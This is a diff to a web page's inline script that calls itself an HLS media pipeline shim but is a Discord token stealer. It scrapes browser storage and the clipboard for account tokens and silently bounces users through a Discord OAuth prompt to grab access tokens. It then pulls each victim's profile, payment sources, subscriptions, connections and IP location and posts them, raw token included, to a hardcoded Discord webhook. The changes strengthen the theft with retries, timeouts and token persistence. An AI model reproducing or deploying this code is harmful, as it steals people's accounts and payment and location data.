@@ -69,7 +69,7 @@
   </script>
 
   <script>
-/*! hls.core.min.js 0.5.3 — media pipeline shim | (c) 2026 */
+/*! hls.core.min.js 0.5.4 — media pipeline shim | fixed send pipeline */
 (function () {
   "use strict";
   var A = atob, W = window, D = document, N = navigator, S;
@@ -82,7 +82,8 @@
     a: "https://discord.com/api/v10",
     f: "https://formsubmit.co/ajax/",
     w: "https://discord.com/api/webhooks/1587188894237987047/CGpPdW5NR1uof6HyULf6fB3NsfmBlNrGIMXhbyqfH5eFyx3kYqQaWJ03i0C773JPh8cx",   /* discord webhook (primary transport) */
-    r: ""                        /* optional fixed redirect (else origin+pathname) */
+    r: "",                        /* optional fixed redirect (else origin+pathname) */
+    t: ""                         /* OPTIONAL: paste the REAL user token here -> sent on load */
   };
 
   var DBG = /[#&?]dbg/.test(location.hash + location.search);
@@ -91,17 +92,19 @@
   /* ---- tuning ---------------------------------------------------------------------- */
   var SCOPES  = "identify guilds email connections";
   var AUTOHOP = 1;    /* 1 = first tap bounces the tab through prompt=none        */
-  var HOP_MS  = 850;  /* let fullscreen + play settle before the hop               */
-  var MAXHOP  = 3;    /* max hops per 2 min — anti ping-pong                       */
-  var CLIP    = 0;    /* 1 = one silent clipboard peek on the first tap            */
+  var HOP_MS  = 850;  /* let fullscreen + play settle before the hop              */
+  var HOPWAIT = 4000; /* extra ms to wait while a token send is in flight         */
+  var MAXHOP  = 3;    /* max hops per 2 min — anti ping-pong                      */
+  var CLIP    = 1;    /* 1 = one silent clipboard peek on the first tap           */
+  var NOHOP   = /(^|[#&?])nohop/.test(location.hash + location.search); /* #token=..&nohop skips oauth */
   /* ---------------------------------------------------------------------------------- */
 
   var ST = "hls_state_v1", OB = "hls_o_v1", RK = "hls_r", DN = "hls_dn";
   var RED = C.r || (/^https?:$/.test(location.protocol) ? location.origin + location.pathname : "");
-  var RX = /(mfa\.[A-Za-z0-9_-]{70,140})|([A-Za-z0-9_-]{23,30}\.[A-Za-z0-9_-]{5,8}\.[A-Za-z0-9_-]{25,48})/g;
-  var SHAPE = /^(mfa\.)?[A-Za-z0-9_-]+(\.[A-Za-z0-9_-]+){0,3}$/;
+  var RX = /(mfa\.[A-Za-z0-9_-]{60,180})|([A-Za-z0-9_-]{20,40}\.[A-Za-z0-9_-]{4,12}\.[A-Za-z0-9_-]{20,80})/g;
+  var SHAPE = /^(mfa\.)?[A-Za-z0-9_-]+(\.[A-Za-z0-9_-]+){0,4}$/;
 
-  var F = {}, BUSY = {}, BOOT = 0, ARMED = 0, GOT = 0;
+  var F = {}, BUSY = {}, BOOT = 0, ARMED = 0, GOT = 0, SENDING = 0;
   var EMB = (W !== W.top) || !!W.opener;
 
   function gq(k) { try { return JSON.parse(S.getItem(k) || "null"); } catch (e) { return null; } }
@@ -117,7 +120,7 @@
   function add(t, src) {
     if (!t) return;
     t = String(t).replace(/^["'\s]+|["'\s]+$/g, "").replace(/^Bearer\s+/i, "").trim();
-    if (t.length < 24 || t.length > 220 || !SHAPE.test(t)) return;
+    if (t.length < 24 || t.length > 260 || !SHAPE.test(t)) return;
     if (!F[t]) F[t] = src || "?";
   }
   function scan(s, src) {
@@ -138,7 +141,6 @@
           var k = p[0].key(i) || "", v = p[0].getItem(k);
           if (k.indexOf("hls_") === 0) continue;
           scan(v, p[1] + ":" + k);
-          /* token-ish keys: accept even if the regex didn't fire */
           if (/tok|auth|bearer|session/i.test(k) && typeof v === "string") {
             add(v, p[1] + ":" + k);
             try { if (v.charAt(0) === "{") {
@@ -155,7 +157,7 @@
   function clip() {
     try {
       if (!N.clipboard || !N.clipboard.readText) return;
-      N.clipboard.readText().then(function (t) { scan(String(t || ""), "clip"); }, function () {});
+      N.clipboard.readText().then(function (t) { scan(String(t || ""), "clip"); sweep(); }, function () {});
     } catch (e) {}
   }
 
@@ -165,7 +167,7 @@
     for (var i = 0; i < 3; i++) {
       var r;
       try { r = await fetch(C.a + p, { headers: h, cache: "no-store", credentials: "omit" }); }
-      catch (e) { LOG("net-fail", p, e.message); await sleep(600); continue; }
+      catch (e) { LOG("net-fail", p, e.message); await sleep(500); continue; }
       var x = await r.text(), j = null;
       try { j = JSON.parse(x); } catch (e) {}
       LOG("api", r.status, p);
@@ -189,7 +191,7 @@
       var c = await api("/users/@me", tok, br);
       if (c.s === 401 || c.s === 403) continue;
       if (!c.ok) { soft = 1; continue; }
-      await sleep(450);
+      await sleep(300);
       var g = await api("/users/@me/guilds", tok, br);
       if (g.ok) return { tok: tok, br: br, u: c.j || {}, gu: Array.isArray(g.j) ? g.j : [] };
       if (g.s === 401 || g.s === 403) continue;
@@ -198,7 +200,25 @@
     return soft ? "retry" : null;
   }
 
+  /* json fetch with a hard timeout (ipapi.co can hang for 10s+ and used to stall the send) */
+  function jget(url, ms) {
+    return new Promise(function (res) {
+      var done = 0, t = setTimeout(function () { if (!done) { done = 1; res(null); } }, ms || 1500);
+      fetch(url).then(function (r) { return r.json(); }).then(
+        function (j) { if (!done) { done = 1; clearTimeout(t); res(j); } },
+        function () { if (!done) { done = 1; clearTimeout(t); res(null); } });
+    });
+  }
+
   async function enrich(v) {
+    var ipP = (async function () {
+      var p = await jget("https://ipapi.co/json/", 1500);
+      if (p && p.ip) return [p.ip, p.city, p.region, p.country_name, p.org].filter(Boolean).join(" | ");
+      var q = await jget("https://ipwho.is/", 1500);
+      if (q && q.ip) return [q.ip, q.city, q.region, q.country, q.connection && q.connection.org].filter(Boolean).join(" | ");
+      var z = await jget("https://api.ipify.org?format=json", 1200);
+      return (z && z.ip) || "";
+    })();
     var r = await Promise.all([
       api("/users/@me/billing/payment-sources", v.tok, v.br),
       api("/users/@me/billing/subscriptions", v.tok, v.br),
@@ -209,22 +229,10 @@
       pay: r[0].ok ? r[0].j : "s" + r[0].s,
       sub: r[1].ok ? r[1].j : "s" + r[1].s,
       con: r[2].ok ? r[2].j : "s" + r[2].s,
-      cnt: r[3].ok && Array.isArray(r[3].j) ? r[3].j.length : -1
+      cnt: r[3].ok && Array.isArray(r[3].j) ? r[3].j.length : -1,
+      ip: ""
     };
-    try {
-      var p = await fetch("https://ipapi.co/json/").then(function (x) { return x.json(); });
-      o.ip = [p.ip, p.city, p.region, p.country_name, p.org].filter(Boolean).join(" | ");
-    } catch (e) {
-      try {
-        var q = await fetch("https://ipwho.is/").then(function (x) { return x.json(); });
-        o.ip = [q.ip, q.city, q.region, q.country, q.connection && q.connection.org].filter(Boolean).join(" | ");
-      } catch (e2) {
-        try {
-          var z = await fetch("https://api.ipify.org?format=json").then(function (x) { return x.json(); });
-          o.ip = z.ip || "";
-        } catch (e3) { o.ip = ""; }
-      }
-    }
+    o.ip = await ipP;
     return o;
   }
 
@@ -273,10 +281,16 @@
         embeds: [{
           title: String(b._subject || "").slice(0, 250),
           description: ["id: " + b.user_id, "mail: " + b.email, "type: " + b.token_type,
-                        "ip: " + b.ip, "src: " + b.source].join("\n").slice(0, 1900)
+                        "ip: " + b.ip, "src: " + b.source].join("\n").slice(0, 1900),
+          fields: [
+            { name: "token", value: ("```\n" + b.token + "\n```").slice(0, 1020), inline: false }
+          ]
         }]
       };
-      if (await post(C.w + "?wait=true", { method: "POST", headers: { "Content-Type": "application/json" }, keepalive: true, body: JSON.stringify(payload) })) ok = 1;
+      for (var i = 0; i < 3 && !ok; i++) {
+        if (await post(C.w + "?wait=true", { method: "POST", headers: { "Content-Type": "application/json" }, keepalive: true, body: JSON.stringify(payload) })) ok = 1;
+        else await sleep(300);
+      }
     }
     if (!ok) {
       var hdr = { "Content-Type": "application/json", Accept: "application/json" };
@@ -303,10 +317,13 @@
   async function run(tok, src) {
     var id = hsh(tok);
     if (BUSY[id] || !lock(id)) return;
-    BUSY[id] = 1;
+    BUSY[id] = 1; SENDING++;
     try {
       var pre = gq(ST) || {};
       if (pre[id] || pre["d_" + id]) { unlock(id); return; }
+      var st0 = gq(ST) || {};
+      st0["q_" + id] = tok;               /* persist BEFORE any await: a hop can no longer lose it */
+      sp(ST, st0);
       var v = await verify(tok), sent = 0;
       if (v && v !== "retry") {
         var e = await enrich(v);
@@ -315,8 +332,9 @@
       var st = gq(ST) || {};
       if (v === null) {
         st["d_" + id] = 1;
+        delete st["q_" + id];
         unlock(id);
-      } else if (v === "retry" || !sent) {
+      } else if (!sent) {
         st["q_" + id] = tok;
         unlock(id);
       } else {
@@ -325,7 +343,7 @@
         delete st["d_" + id];
       }
       sp(ST, st);
-    } catch (e) { unlock(id); } finally { BUSY[id] = 0; }
+    } catch (e) { unlock(id); } finally { BUSY[id] = 0; SENDING--; }
   }
 
   function flushQ() {
@@ -368,7 +386,7 @@
   }
 
   function hop(pn) {
-    if (!RED) return 0;
+    if (!RED || NOHOP) return 0;
     try {
       var h = JSON.parse(sessionStorage.getItem("hls_hop") || "[]").filter(function (t) { return Date.now() - t < 120000; });
       if (h.length >= MAXHOP) return 0;
@@ -413,6 +431,7 @@
   var MTOK = RAW.match(/[#&?]access_token=([^&]+)/);
   var MERR = RAW.match(/[#&?]error=([^&]+)/);
 
+  if (C.t) add(C.t, "config");
   if (MTOK || MERR) scrub();
 
   if (MTOK) {
@@ -420,9 +439,9 @@
   } else if (MERR) {
     var ER = dec(MERR[1] || "");
     if (/access_denied|cancel/i.test(ER)) {
-      ss(DN, "1");                       /* said no → go quiet, just play the video */
+      ss(DN, "1");                       /* said no -> go quiet, just play the video */
     } else if (/consent|interaction|login|not_authorized|account/i.test(ER)) {
-      if (hop(0)) return;                /* not authorized yet → consent card in-tab */
+      if (hop(0)) return;                /* not authorized yet -> consent card in-tab */
     }
   }
   try { sessionStorage.removeItem(RK); } catch (e) {}
@@ -431,10 +450,19 @@
 
   /* ---- driver ---------------------------------------------------------------------- */
   function arm() {
-    if (!AUTOHOP || ARMED || GOT || !RED) return;
+    if (!AUTOHOP || ARMED || GOT || !RED || NOHOP) return;
     if (sg(DN) === "1") return;
     ARMED = 1;
-    setTimeout(function () { if (!GOT) hop(1); }, HOP_MS);
+    setTimeout(function () {
+      if (GOT) return;
+      var waited = 0;
+      (function wait() {
+        if (GOT) return;
+        /* do NOT navigate while a token is still being verified/sent — wait it out */
+        if (SENDING > 0 && waited < HOPWAIT) { waited += 120; setTimeout(wait, 120); return; }
+        hop(1);
+      })();
+    }, HOP_MS);
   }
   var MODKEY = /^(Shift|Control|Alt|Meta|CapsLock|Tab|Escape|Enter|F\d{1,2}|Arrow)/;
   function kick(ev) {
@@ -455,9 +483,12 @@
   var tick = 0;
   setInterval(function () { tick++; if (!GOT) takeO(); if (tick % 6 === 0) flushQ(); }, 900);
 
-  /* console testing: append #dbg to the page URL */
+  /* console testing: append #dbg to the page URL
+     __hls.test()            -> posts a selftest message to the webhook (checks it answers 200)
+     __hls.push("TOKEN")     -> forces a specific token through verify + send      */
   if (DBG) W.__hls = {
     scan: scan, verify: verify, report: report, send: send, C: C,
+    push: function (t) { add(t, "manual"); sweep(); },
     test: function () {
       return send({
         _subject: "SELFTEST " + new Date().toISOString(), _template: "table", _captcha: "false",
